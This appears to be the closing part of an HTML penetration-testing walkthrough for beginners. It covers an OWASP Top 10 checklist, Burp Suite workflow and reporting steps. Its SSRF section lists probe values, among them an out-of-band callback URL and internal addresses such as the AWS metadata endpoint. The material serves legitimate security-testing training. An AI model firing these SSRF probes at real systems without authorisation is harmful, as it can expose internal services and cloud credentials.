+<li><input type="checkbox" > <strong>A04 — Insecure Design</strong> — Business logic flaws, missing security controls</li>
+<li><input type="checkbox" > <strong>A05 — Security Misconfiguration</strong> — Default credentials, exposed .env, verbose errors</li>
+<li><input type="checkbox" > <strong>A06 — Vulnerable & Outdated Components</strong> — Check versions vs CVE database</li>
+<li><input type="checkbox" > <strong>A07 — Identification & Authentication Failures</strong> — Weak passwords, no MFA, session fixation</li>
+<li><input type="checkbox" > <strong>A08 — Software & Data Integrity Failures</strong> — CI/CD pipeline security, unverified updates</li>
+<li><input type="checkbox" > <strong>A09 — Security Logging & Monitoring Failures</strong> — Test if attacks are detected and logged</li>
+<li><input type="checkbox" > <strong>A10 — Server-Side Request Forgery (SSRF)</strong> — Test URL parameters that fetch remote content</li>
+</ul>
+
+<hr>
+
+<h2>SSRF Quick Test</h2>
+
+<p><strong>OTG-SSRF — Server-Side Request Forgery</strong></p>
+
+<pre><code># Look for parameters that fetch URLs:
+?url=https://example.com
+?webhook=https://example.com
+?fetch=https://example.com
+?proxy=https://example.com
+
+# Test with your Burp Collaborator URL or canary token:
+?url=https://your-burp-collaborator-id.burpcollaborator.net
+
+# Test for internal access:
+?url=http://127.0.0.1:80
+?url=http://169.254.169.254/latest/meta-data/   # AWS metadata endpoint
+?url=http://192.168.1.1/admin</code></pre>
+
+<p><strong>If the server makes a request to your Burp Collaborator → SSRF confirmed.</strong></p>
+
+<hr>
+
+<h2>Reporting Your OWASP Findings</h2>
+
+<p>When using the report tool, map your findings to their OWASP categories:</p>
+
+<table>
+<thead><tr><th>Finding</th><th>OWASP Category</th><th>CWE</th></tr></thead><tbody>
+</tbody></table>
+<p>Include the OWASP category and CWE ID in your finding's References field in the report.</p>
+
+<hr>
+
+<h2>Quick Reference — Burp Suite Workflow</h2>
+
+<pre><code>1. Set proxy: Burp → 127.0.0.1:8080, Browser → 127.0.0.1:8080
+2. Browse entire application to populate Site Map
+3. Use Repeater for manual request manipulation
+4. Use Intruder for brute force and fuzzing
+5. Use Scanner (Pro) for automated discovery
+6. Use Collaborator for out-of-band testing (SSRF, XXE, blind injection)
+7. Export project file at end of engagement</code></pre>
+
+<hr>
+
+<h2>End of Engagement Checklist</h2>
+
+<ul>
+<li><input type="checkbox" > All OWASP Top 10 categories tested</li>
+<li><input type="checkbox" > All input fields tested for injection</li>
+<li><input type="checkbox" > Authentication fully tested</li>
+<li><input type="checkbox" > Session management tested</li>
+<li><input type="checkbox" > All findings manually verified (no unconfirmed scanner results)</li>
+<li><input type="checkbox" > Evidence (screenshots, Burp requests) saved for every finding</li>
+<li><input type="checkbox" > CVSS scores calculated</li>
+<li><input type="checkbox" > OWASP category and CWE mapped to each finding</li>
+<li><input type="checkbox" > Report Tool completed using Guide 1 (Report Field Helper)</li>
+<li><input type="checkbox" > Report reviewed before delivery</li>
+</ul>
+
+<hr>
+
+<p><em>OWASP Testing Guide Walkthrough v1.0 — For beginner penetration testers</em></p>
+<p><em>Reference: https://owasp.org/www-project-web-security-testing-guide/</em></p>
+
+</div>
+
+<div class="doc-footer">
+  <div>Penetration Testing Walkthrough — OWASP</div>
+  <span>v1.0 — 2026</span>
+</div>
+
+</body>
+</html>
